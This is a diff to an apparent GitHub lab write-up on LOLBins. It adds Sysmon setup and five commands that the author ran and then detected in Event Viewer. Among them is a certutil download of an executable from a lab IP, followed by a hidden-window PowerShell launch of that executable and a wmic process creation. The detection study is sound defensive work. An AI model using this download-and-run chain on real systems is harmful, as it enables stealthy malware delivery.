@@ -350,27 +350,35 @@ Its similar to regsvr32 in the sense that it allows for the ability to run malwa
 
 ## Detection
 
+As seen below I set up and configured Sysmon to use the XML configuration file from SwiftOnSecurity as a default configuration on what to log
+
+<img width="1025" height="451" alt="image" src="https://github.com/user-attachments/assets/ec444cfd-f030-48c0-aafd-d5f3075103b0" />
+
+
 Below is 5  LOLBins that I executed and detected through  Event Viewer through Sysmon
 
 
-cmd.exe /C "wmic path win32_logicaldisk get caption,filesystem,freespace,size,volumename" 
+**Command ran:** cmd.exe /C "wmic path win32_logicaldisk get caption,filesystem,freespace,size,volumename" 
 
 <img width="1397" height="1046" alt="image" src="https://github.com/user-attachments/assets/f6b4ffea-1406-4adb-bc44-7133c37fb445" />
 
-wmic.exe process call create "C:\temp\update.exe" 
+**Command ran:** wmic.exe process call create "C:\temp\update.exe" 
 
 <img width="899" height="918" alt="image" src="https://github.com/user-attachments/assets/f6593add-9acd-4ccf-a538-1e5cccc30ee7" />
 
-certutil -urlcache -split -f http://10.0.17.36:700/missing.exe C:\temp\missing.exe
+**Command ran:** certutil -urlcache -split -f http://10.0.17.36:700/missing.exe C:\temp\missing.exe
 
 <img width="933" height="942" alt="image" src="https://github.com/user-attachments/assets/a5366d51-3a28-4f4d-8bf1-5cd38e0a486d" />
 
-powershell.exe start-process -filepath C:\temp\missing.exe -windowstyle Hidden 
+**Command ran:** powershell.exe start-process -filepath C:\temp\missing.exe -windowstyle Hidden 
 
 <img width="925" height="930" alt="image" src="https://github.com/user-attachments/assets/2c6ee24a-19b2-414c-b82c-8fad24ead84c" />
 
-netstat -ano
+**Command ran:** netstat -ano
 <img width="925" height="960" alt="image" src="https://github.com/user-attachments/assets/5aa6fec2-225c-4756-b014-b2d2675315bd" />
+
+Here is a Threat Report that I made
+[ThreatReport.pdf](https://github.com/user-attachments/files/32207899/ThreatReport.pdf)
 
 ## Questions
 
